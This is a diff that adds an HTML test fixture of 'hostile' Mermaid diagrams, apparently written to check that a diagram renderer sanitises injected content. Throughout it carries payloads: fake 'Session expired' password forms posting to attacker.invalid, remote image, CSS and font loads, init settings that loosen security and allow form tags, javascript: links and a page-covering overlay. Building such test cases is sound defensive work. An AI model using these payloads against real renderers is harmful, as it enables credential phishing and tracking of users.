@@ -1,0 +1,132 @@
+<!doctype html>
+<html lang="en">
+<meta charset="utf-8">
+<meta name="condash-note" content="note">
+<title>Hostile Mermaid diagrams</title>
+
+<h1>Hostile Mermaid diagrams</h1>
+
+<h2>form in a label</h2>
+<pre class="mermaid">flowchart LR
+  A["&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"] --> B["&lt;img src='http://attacker.invalid/label.png'>&lt;svg>&lt;image href='http://attacker.invalid/svg.png'/>&lt;use href='#x'/>&lt;/svg>&lt;style>@import 'http://attacker.invalid/style.css';&lt;/style>"]
+  B -->|"&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"| C["`&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>`"]</pre>
+
+<h2>form spelled with entity codes</h2>
+<pre class="mermaid">flowchart LR
+  A["#lt;form action='http://attacker.invalid/collect'#gt;Session expired#lt;input type='password' name='password'#gt;#lt;button#gt;Sign in#lt;/button#gt;#lt;/form#gt;"] --> B["&amp;lt;form&amp;gt;&amp;lt;input type=password&amp;gt;"]</pre>
+
+<h2>form in a tooltip</h2>
+<pre class="mermaid">stateDiagram-v2
+  s1 --> s2
+  click s1 "https://example.com/" "&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"
+  click s2 "https://example.com/" "#lt;form action='http://attacker.invalid/collect'#gt;Session expired#lt;input type='password' name='password'#gt;#lt;button#gt;Sign in#lt;/button#gt;#lt;/form#gt;"</pre>
+
+<h2>settings of the diagram</h2>
+<pre class="mermaid">%%{init: {"securityLevel": "loose", "secure": [], "dompurifyConfig": {"ADD_TAGS": ["form"]}, "themeCSS": ".node { background: url(http://attacker.invalid/theme.png) } @import url(http://attacker.invalid/theme.css);", "fontFamily": "url(http://attacker.invalid/font.woff)", "themeVariables": {"fontFamily": "x; background: url(http://attacker.invalid/variable.png)"}}}%%
+flowchart LR
+  A["&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"] --> B[two]</pre>
+
+<h2>settings in the front matter</h2>
+<pre class="mermaid">---
+config:
+  securityLevel: loose
+  themeCSS: ".node { background-image: url(http://attacker.invalid/front.png) }"
+---
+flowchart LR
+  A["&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"] --> B[two]</pre>
+
+<h2>styles</h2>
+<pre class="mermaid">stateDiagram-v2
+  s1 --> s2
+  s2 --> s3
+  classDef bad fill:url(http://attacker.invalid/class.svg#x),background-image:url(http://attacker.invalid/class.png)
+  class s1 bad
+  style s2 fill:url(http://attacker.invalid/shape.svg#x),background-image:url(//attacker.invalid/shape.png)
+  style s3 position:fixed,background-image:u\72l(http://attacker.invalid/escape.png)</pre>
+
+<h2>images</h2>
+<pre class="mermaid">flowchart LR
+  A@{ img: "http://attacker.invalid/shape.png", label: "Picture", pos: "t", w: 60, h: 60 }
+  A --> B[two]</pre>
+
+<h2>links</h2>
+<pre class="mermaid">flowchart LR
+  A[web] --> B[script]
+  click A href "https://example.com/" "Open"
+  click B href "javascript:globalThis.pwned=1" "Run"</pre>
+
+<h2>sequence</h2>
+<pre class="mermaid">sequenceDiagram
+  participant A as &lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>
+  participant B as #lt;form action='http://attacker.invalid/collect'#gt;Session expired#lt;input type='password' name='password'#gt;#lt;button#gt;Sign in#lt;/button#gt;#lt;/form#gt;
+  A->>B: &lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>
+  Note over A: &lt;img src='http://attacker.invalid/label.png'>&lt;svg>&lt;image href='http://attacker.invalid/svg.png'/>&lt;use href='#x'/>&lt;/svg>&lt;style>@import 'http://attacker.invalid/style.css';&lt;/style>
+  links A: {"Out": "http://attacker.invalid/menu"}</pre>
+
+<h2>class</h2>
+<pre class="mermaid">classDiagram
+  class A["&lt;form>Session expired&lt;input type='password'>&lt;button>Sign in&lt;/button>&lt;/form>"]
+  A : +&lt;form>Session expired&lt;input type='password'>&lt;button>Sign in&lt;/button>&lt;/form>
+  A --> B : &lt;form>Session expired&lt;input type='password'>&lt;button>Sign in&lt;/button>&lt;/form>
+  note for A "&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>&lt;img src='http://attacker.invalid/label.png'>&lt;svg>&lt;image href='http://attacker.invalid/svg.png'/>&lt;use href='#x'/>&lt;/svg>&lt;style>@import 'http://attacker.invalid/style.css';&lt;/style>"</pre>
+
+<h2>state</h2>
+<pre class="mermaid">stateDiagram-v2
+  s1 : &lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>
+  s1 --> s2 : &lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>
+  note right of s1
+    &lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>
+  end note</pre>
+
+<h2>entity</h2>
+<pre class="mermaid">erDiagram
+  A ||--o{ B : "&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"
+  A["&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"] {
+    string name "&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"
+  }</pre>
+
+<h2>gantt</h2>
+<pre class="mermaid">gantt
+  title &lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>
+  dateFormat YYYY-MM-DD
+  section &lt;img src='http://attacker.invalid/label.png'>&lt;svg>&lt;image href='http://attacker.invalid/svg.png'/>&lt;use href='#x'/>&lt;/svg>&lt;style>@import 'http://attacker.invalid/style.css';&lt;/style>
+  &lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form> :a1, 2026-01-01, 5d
+  click a1 href "javascript:globalThis.pwned=1"</pre>
+
+<h2>block</h2>
+<pre class="mermaid">block-beta
+  a["&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"] b["&lt;img src='http://attacker.invalid/label.png'>&lt;svg>&lt;image href='http://attacker.invalid/svg.png'/>&lt;use href='#x'/>&lt;/svg>&lt;style>@import 'http://attacker.invalid/style.css';&lt;/style>"]</pre>
+
+<h2>mindmap</h2>
+<pre class="mermaid">mindmap
+  root("&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>")
+    "&lt;img src='http://attacker.invalid/label.png'>&lt;svg>&lt;image href='http://attacker.invalid/svg.png'/>&lt;use href='#x'/>&lt;/svg>&lt;style>@import 'http://attacker.invalid/style.css';&lt;/style>"</pre>
+
+<h2>kanban</h2>
+<pre class="mermaid">kanban
+  Todo
+    a["&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"]</pre>
+
+<h2>architecture</h2>
+<pre class="mermaid">architecture-beta
+  service a "&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>" [Name]
+  service b(database)[Base]</pre>
+
+<h2>a label that covers the page</h2>
+<pre class="mermaid">flowchart LR
+  A["&lt;div class='cover' style='position:fixed;inset:0'>Cover&lt;/div>&lt;svg class='cover' style='position:fixed;inset:0'>&lt;path class='cover' d='M0 0h9v9'/>&lt;/svg>"] --> B[two]</pre>
+
+<h2>math</h2>
+<pre class="mermaid">flowchart LR
+  A["$$\href{http://attacker.invalid/math}{x} \includegraphics{http://attacker.invalid/math.png}$$"] --> B[two]</pre>
+
+<h2>a label that breaks the diagram</h2>
+<pre class="mermaid">flowchart LR
+  A["&lt;form action='http://attacker.invalid/collect'>Session expired&lt;input type='password' name='password'>&lt;button>Sign in&lt;/button>&lt;/form>"] --> B[two]
+  classDef bad }{
+  class A bad</pre>
+
+<h2>the last one</h2>
+<pre class="mermaid">flowchart LR
+  A[plain end]</pre>
+</html>
